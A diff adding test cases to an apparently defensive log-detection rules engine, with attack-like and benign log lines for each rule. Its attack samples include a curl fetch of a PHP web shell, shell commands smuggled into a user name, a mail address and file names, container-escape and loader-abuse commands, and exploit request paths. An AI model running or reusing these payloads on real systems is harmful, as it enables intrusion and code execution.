+    "Many Forged Page States Refused by a Web Site": (many(6, lambda i: win(1316, i, "Application", Provider="ASP.NET 4.0.30319.0", Data="4009\nViewstate verification failed.")), many(3, lambda i: win(1316, i, "Application", Provider="ASP.NET 4.0.30319.0", Data="4009\nViewstate verification failed."))),
+    "Web Server Process Looks for the Key of the Site": ([cmd(S32 + "findstr.exe", "findstr /s /i validationKey C:\\inetpub\\*.config", ParentImage=S32 + "cmd.exe")], [cmd(S32 + "findstr.exe", "findstr /i error C:\\inetpub\\logs\\a.log", ParentImage=S32 + "cmd.exe")]),
+    "Windows Started in Safe Mode": ([win(12, 0, "System", Provider="Microsoft-Windows-Kernel-General", BootMode="1")], [win(12, 0, "System", Provider="Microsoft-Windows-Kernel-General", BootMode="0")]),
+    "Account Created and Deleted Within Minutes": ([win(4720, 0, TargetSid="S-1-5-21-1-2-3-1200", TargetUserName="t1"), win(4726, 60, TargetSid="S-1-5-21-1-2-3-1200", TargetUserName="t1")], [
+        win(4720, 0, TargetSid="S-1-5-21-1-2-3-1200", TargetUserName="t1"), win(4726, 60, TargetSid="S-1-5-21-1-2-3-1100", TargetUserName="t0")]),
+    "Many Accounts Tried From One Session With Their Passwords": (many(6, lambda i: win(4648, i, SubjectUserName="bob", TargetUserName=f"user{i}")), many(9, lambda i: win(4648, i, SubjectUserName="bob", TargetUserName="adm-bob")) + many(9, lambda i: win(4648, i, SubjectUserName="SRV1$", TargetUserName=f"DWM-{i}"))),
+    "Administrators of Many Machines Listed Over the Network": (many(12, lambda i: {**win(4799, i, SubjectUserName="bob", CallerProcessName="-"), "Computer": f"pc{i}"}), many(12, lambda i: win(4799, i, SubjectUserName="bob", CallerProcessName="-")) + many(12, lambda i: {**win(4799, i, SubjectUserName="SCAN$", CallerProcessName="-"), "Computer": f"pc{i}"})),
+    "Many Different Commands That Look Around the Machine": ([cmd(S32 + x + ".exe", x, i) for i, x in enumerate(LOOK)], [cmd(S32 + x + ".exe", x, i) for i, x in enumerate(LOOK[:4])] + many(30, lambda i: cmd(S32 + "ipconfig.exe", "ipconfig /all", i))),
+    "Service Account of a Server Changed to a User": ([log("su[7]", "Successful su for bob by www-data"), log("su[7]", "(to bob) www-data on pts/1"), log("su[7]", "pam_unix(su:session): session opened for user bob(uid=1000) by (uid=33)")],
+                                                      [log("su[7]", "Successful su for postgres by root"), log("su[7]", "pam_unix(su:session): session opened for user postgres(uid=113) by (uid=0)"), log("su[7]", "(to root) bob on pts/1")]),
+    "Administrator Command Run in Another Root Folder": ([log("sudo", "     bob : TTY=pts/0 ; PWD=/tmp ; CHROOT=/tmp/x ; USER=root ; COMMAND=/bin/woot")], [log("sudo", "     bob : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/bin/ls"), log("sudo", "     bob : TTY=pts/0 ; PWD=/ ; CHROOT=/srv/build ; USER=root ; COMMAND=/bin/make")]),
+    "Program With Administrator Rights Crashed in the Loader": ([log("kernel", "[869507.5] su[1433535]: segfault at 7f1f9b891000 ip 00007f1f9b870d7d sp 00007ffd5dab97f0 error 6 in ld-linux-x86-64.so.2[7f1f9b85e000+25000]")], [log("kernel", "[869507.5] nginx[14]: segfault at 0 ip 0 sp 0 error 6 in libc.so.6[7f1f9b85e000+25000]")]),
+    "Many Sign-ins to SSH Left Open Until They Ended": (many(12, lambda i: f"Dec 20 10:00:{i:02d} web1 sshd[{i}]: fatal: Timeout before authentication for {BAD} port 4{i:03d}"), many(3, lambda i: f"Dec 20 10:00:{i:02d} web1 sshd[{i}]: fatal: Timeout before authentication for {BAD} port 4{i:03d}")),
+    "Schedule of a Service Account Replaced": ([log("crontab[81]", "(www-data) REPLACE (www-data)")], [log("crontab[81]", "(bob) REPLACE (bob)"), log("crontab[81]", "(www-data) LIST (www-data)")]),
+    "Web Application Started a Shell": (["\u2a2f [Error: spawnSync /bin/sh ETIMEDOUT] {", "  syscall: 'spawnSync /bin/sh',"], ["Error: connect ETIMEDOUT 10.0.0.7:5432", "Error: spawn node ENOENT"]),
+    "Shell in an Application Log Does Not Find a Download Tool": (["/bin/sh: ./bot: not found", "sh: 1: curl: not found"], ["/bin/sh: jq: not found", "GET /curl: not found"]),
+    "All Other Sessions of a Database Stopped": (["2026-12-20 10:00:00 UTC [71] LOG:  statement: SELECT pg_terminate_backend(pg_stat_activity.pid) FROM pg_stat_activity WHERE datname = 'shop'"], ["2026-12-20 10:00:00 UTC [71] LOG:  statement: SELECT pid, query FROM pg_stat_activity"]),
+    "Many Search Indexes Deleted": (many(12, lambda i: f"[2026-12-20T10:00:{i:02d},101][INFO ][o.e.c.m.MetadataDeleteIndexService] [node-1] [shop{i}/Zx{i}] deleting index"), many(12, lambda i: f"[2026-12-20T10:00:{i:02d},101][INFO ][o.e.c.m.MetadataDeleteIndexService] [node-1] [logs-2026.11.{i + 10}/Zx{i}] deleting index")),
+    "Container Changes the Release Program of the Machine": ([cmd("/usr/bin/bash", "bash -c echo /cmd > /tmp/cgrp/release_agent")], [cmd("/usr/bin/cat", "cat /etc/hosts")]),
+    "Crash Program of the Kernel Changed": ([cmd("/usr/bin/bash", "bash -c echo '|/tmp/x' > /proc/sys/kernel/core_pattern")], [cmd("/usr/sbin/sysctl", "sysctl -w kernel.core_pattern=|/usr/share/apport/apport %p"), cmd("/usr/bin/cat", "cat /proc/sys/kernel/core_pattern")]),
+    "Control Socket of Docker Used by Hand": ([cmd("/usr/bin/curl", "curl -s --unix-socket /var/run/docker.sock http://localhost/containers/json")], [cmd("/usr/bin/curl", "curl -s http://localhost:8080/health")]),
+    "Process Hidden With a Mount": ([cmd("/usr/bin/mount", "mount -o bind /tmp/empty /proc/4242")], [cmd("/usr/bin/mount", "mount -t proc proc /proc"), cmd("/usr/bin/mount", "mount --bind /srv/a /srv/b")]),
+    "Loader Setting Used With a Program That Has Administrator Rights": ([cmd("/usr/bin/env", "env -i GLIBC_TUNABLES=glibc.malloc.mxfast=glibc.malloc.mxfast=A /usr/bin/su --help"), cmd("/usr/bin/bash", "bash -c LD_PRELOAD=/tmp/x.so ls")], [
+        cmd("/usr/bin/env", "env GLIBC_TUNABLES=glibc.malloc.arena_max=2 /opt/shop/server"), cmd("/usr/bin/bash", "bash -c LD_PRELOAD=/usr/lib/libjemalloc.so.2 redis-server")]),
+    "Kernel Settings Changed for Mining": ([cmd("/usr/sbin/wrmsr", "wrmsr -a 0x1a4 0xf"), cmd("/usr/sbin/modprobe", "modprobe msr allow_writes=on")], [cmd("/usr/sbin/modprobe", "modprobe overlay"), cmd("/usr/sbin/sysctl", "sysctl -w vm.nr_hugepages=0")]),
+    "Known Attack Path in a Web Request, Answered": ([get(x, 200) for x in ("/app/..;/manager/html", "/bin/get/Main/SolrSearch?media=rss&text=%7D%7D%7B%7Basync%7D%7D%7B%7Bgroovy%7D%7Dprintln(%22x%22.execute())", "/webtools/control/forgotPassword/ProgramExport",
+        "/cgi-bin/nas_sharing.cgi?user=x&passwd=&cmd=15&system=aWQ", "/app?service=page/SetupCompleted", "/api/v1/totp/user-backup-code/../../system/system-information", "/?+--env=local", "/php/utils/createRemoteAppwebSession.php/x.js.map", "/v1/postgres/recovery/backup")],
+        [get("/app/..;/manager/html", 404), get("/bin/get/Main/SolrSearch?media=rss&text=holiday", 200), get("/app/main.js.map", 200), get("/webtools/control/main", 200), get("/docs?topic=env", 200)]),
+    "Options of the Program in a PHP Request": ([get("/index.php?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input", 200)], [get("/index.php?name=%C3%ADdolo", 200), get("/index.php?d=1", 200)]),
+    "Unsigned Sign-in Token in a Web Request": ([get("/api/me?token=" + UNSIGNED, 401)], [get("/api/me?token=" + JWT, 200)]),
+    "Settings of an AI Assistant Served by the Web Server": ([get("/.claude/settings.json", 200), get("/.mcp.json", 200)], [get("/.claude/settings.json", 404), get("/blog/claude/settings", 200)]),
+    "Archive Import of the Mail Server Used": ([ingress("POST", "/service/extension/backup/mboximport?account-name=admin&ow=2&no-switch=1", 401)], [ingress("POST", "/service/soap/SearchRequest", 200)]),
+    "Certificate Asked For Through the Web Page of the Authority": ([ingress("POST", "/certsrv/certfnsh.asp", 200)], [get("/certsrv/certfnsh.asp", 200), ingress("POST", "/certsrv/certfnsh.asp", 401)]),
+    "Code Interface of an AI Application Called": ([ingress("POST", "/api/v1/validate/code", 200)], [ingress("POST", "/api/v1/validate/code", 403), get("/api/v1/validate/code", 200)]),
+    "Snapshots of Many Virtual Machines Removed": (many(4, lambda i: f"2026-12-20T10:00:{i:02d}Z esx1 shell[288199]: [root]: vim-cmd vmsvc/snapshot.removeall {i}"), ["2026-12-20T10:00:00Z esx1 shell[288199]: [root]: vim-cmd vmsvc/snapshot.removeall 4", "2026-12-20T10:00:09Z esx1 shell[288199]: [root]: vim-cmd vmsvc/getallvms"]),
+    "Program Prepared to Encrypt Virtual Machines": (["2026-12-20T10:00:00Z esx1 shell[288199]: [root]: chmod 0777 encrypt.out"], ["2026-12-20T10:00:00Z esx1 shell[288199]: [root]: chmod 0777 backup.sh"]),
+    "Many Virtual Machines Switched Off by One User": (many(8, lambda i: f"Dec 20 10:00:{i:02d} pve pvedaemon[3118]: <root@pam> starting task UPID:pve:0000086F:00005452:5BB320AD:qmstop:10{i}:root@pam:"), many(2, lambda i: f"Dec 20 10:00:{i:02d} pve pvedaemon[3118]: <root@pam> starting task UPID:pve:0000086F:00005452:5BB320AD:qmstop:10{i}:root@pam:")
+                                                       + many(9, lambda i: f"Dec 20 10:00:{i:02d} pve pvedaemon[3118]: <root@pam> starting task UPID:pve:0000086F:00005452:5BB320AD:vzdump:10{i}:root@pam:")),
+    "Backups or Their Storage Deleted": ([veeam(28200, "Backup repository has been deleted")], [veeam(190, "Backup job finished")]),
+    "Protection of the Backup Server Switched Off": ([veeam(40201, "Multi-factor authentication has been disabled")], [veeam(40200, "Multi-factor authentication has been enabled")]),
+    "Backup Server Refused to Delete Backups": ([veeam(41800, "Failed attempt to delete backup")], [veeam(4180, "x")]),
+    "Backup Server Found Malware or Examines Less": ([veeam(41600, "Malware activity detected")], [veeam(110, "Backup job started")]),
+    "Command Hidden in the Log Text of a VPN Gateway": (['Dec 20 10:00:00 ns1 0-PPE-0 : default SSLVPN Message 675 0 : "AAAD API: sending login req to aaad for <pitboss PPE unexpectedly died NSPPE;:`id>/var/tmp/x`;# X>, factor 0"'], ["Dec 20 10:00:00 ns1 pitboss[88]: PPE NSPPE-01 (1234) missed too many heartbeats, restarting"]),
+    "Unknown Device Registered at the Firewall Manager": (['type=event subtype=dvm pri=information desc="Device,manager,generic,information,log" user="device,..." msg="Unregistered device localhost add succeeded" device="localhost"'], ['type=event subtype=dvm pri=information desc="Device" msg="Device branch7 add succeeded" device="branch7"']),
+    "Command in the User Name of a Firewall Sign-in": (['Dec 20 10:00:00 fw1 1,2026/12/20 10:00:00,007,SYSTEM,general,2562,2026/12/20 10:00:00,,general,,0,0,general,informational,"User `curl 203.0.113.9/1.txt -o /var/x.php` logged in via Panorama from Console using http over an SSL connection"'],
+                                                       ['Dec 20 10:00:00 fw1 1,2026/12/20 10:00:00,007,SYSTEM,general,2562,2026/12/20 10:00:00,,general,,0,0,general,informational,"User admin logged in via Panorama from Console using http over an SSL connection"']),
+    "VPN Gateway Asked for Its Sign-in Service Without a Sign-in": ([log("PulseSecure", f"2026-12-20 10:00:00 - vpn1 - [{BAD}] System()[] - AUT31556: Unauthenticated request url /dana-ws/saml.ws came from IP {BAD}")], [log("PulseSecure", "2026-12-20 10:00:00 - vpn1 - [10.0.0.4] bob(Users)[] - AUT22670: Login succeeded")]),
+    "Log Server Removed From a VPN Gateway": ([log("PulseSecure", "vpn1 - [10.0.0.4] admin(Admin Users)[.Administrators] - Syslog server 10.0.0.9 of facility LOCAL0 removed from Events logs"), log("ns1", 'default CMD_EXECUTED 41 0 :  User nsroot - Remote_ip 10.0.0.4 - Command "rm audit syslogAction s1" - Status "Success"')],
+                                              [log("ns1", 'default CMD_EXECUTED 41 0 :  User nsroot - Remote_ip 10.0.0.4 - Command "show audit syslogAction" - Status "Success"')]),
+    "Firewall Failed the Check of Its Start Program": (["Dec 20 10:00:00 fw1 : Bootloader verification failed at address 0x1000"], ["Dec 20 10:00:00 fw1 : Bootloader verification passed"]),
+    "Guest Shell of a Router Used": (["Dec 20 10:00:00 rt1 : %AAA-6-AAA_ACCOUNTING_MESSAGE: update:10.0.7.10@pts/0:admin:guestshell enable (SUCCESS)"], ["Dec 20 10:00:00 rt1 : %AAA-6-AAA_ACCOUNTING_MESSAGE: update:10.0.7.10@pts/0:admin:show version (SUCCESS)"]),
+    "Router Offers Its Configuration to Everybody": (["Dec 20 10:00:00 rt1 : %PARSER-5-CFGLOG_LOGGEDCMD: User:admin  logged command:tftp-server nvram:startup-config"], ["Dec 20 10:00:00 rt1 : %PARSER-5-CFGLOG_LOGGEDCMD: User:admin  logged command:tftp-server flash:phone.bin"]),
+    "Command in the File Name of a Router Command": (["Dec 20 10:00:00 rt1 : %HA_EM-6-LOG: cli: request platform software package describe file bootflash:$(id).bin"], ["Dec 20 10:00:00 rt1 : %HA_EM-6-LOG: cli: request platform software package describe file bootflash:ios.bin"]),
+    "Attack on the VPN Key Exchange of a Firewall": (["Dec 20 10:00:00 fw1 iked[2938]: (203.0.113.1<->203.0.113.2) Received peer certificate chain is longer than 8. Reject this certificate chain"], ["Dec 20 10:00:00 fw1 iked[2938]: (203.0.113.1<->203.0.113.2) Phase 1 completed"]),
+    "Logs of the Network Access Server Deleted": (["Dec 20 10:00:00 ise1 CISE_Administrative_and_Operational_Audit 0000019355 1 0 2026-12-20 10:00:00.015 +02:00 0000341162 59101 NOTICE Log-Files: deleted"], ["Dec 20 10:00:00 ise1 CISE_Administrative_and_Operational_Audit 0000019355 1 0 2026-12-20 10:00:00.015 +02:00 0000341162 51000 NOTICE Administrator-Login: ok"]),
+    "Command in the Address of a Mail": ([log("postfix/smtpd[7]", f'NOQUEUE: reject: RCPT from x[{BAD}]: 550 5.1.1; from=<a@b.example> to=<"aabb$(curl${{IFS}}203.0.113.9)"@mail.example> proto=ESMTP')], [log("postfix/smtp[7]", "4A1: to=<bob@mail.example>, relay=10.0.0.8[10.0.0.8]:25, status=sent (250 2.0.0 Ok)")]),
+})
+
+
 class Rules(unittest.TestCase):
     @classmethod
     def setUpClass(cls):
@@ -310,6 +544,13 @@ class Lines(unittest.TestCase):
                 self.assertEqual(len(got), 1)
                 self.assertIn("web", got[0]["n"]["message"])
                 self.assertFalse(any(x in json.dumps(got) for x in ("Tr0ub4dor", "abcdefg", JWT, "s3cr3tpw", "k-12345678")))
+
+    def test_an_address_in_the_user_name_blames_nobody_else(self):
+        """sshd writes the name as it was typed: "a from 198.51.100.7 port 22 ssh2" is a name"""
+        said = lambda i: f"Dec 20 10:00:{i:02d} web1 sshd[81]: Failed password for invalid user a from 198.51.100.7 port 22 ssh2 from {BAD} port 4{i:03d} ssh2"  # noqa: E731
+        self.assertEqual({r["n"].get("src_ip") for r in read([gke(said(i), i) for i in range(20)]) if (r["raw"] or {}).get("behaviour") == "brute-force"}, {BAD})
+        bye = lambda i: f"Dec 20 10:00:{i:02d} web1 sshd[81]: Received disconnect from {BAD} port 4{i:03d}:11: Failed password for root from 198.51.100.7 port 22 ssh2"  # noqa: E731
+        self.assertEqual([r["n"]["rule"] for r in read([gke(bye(i), i) for i in range(20)]) if (r["raw"] or {}).get("behaviour")], [], "the visitor's own words")
 
     def test_guesses_at_ssh(self):
         self.every_wrapper(many(20, lambda i: f"Dec 20 10:00:{i:02d} web1 sshd[81]: Failed password for root from {BAD} port 4{i:03d} ssh2"), "Brute force")
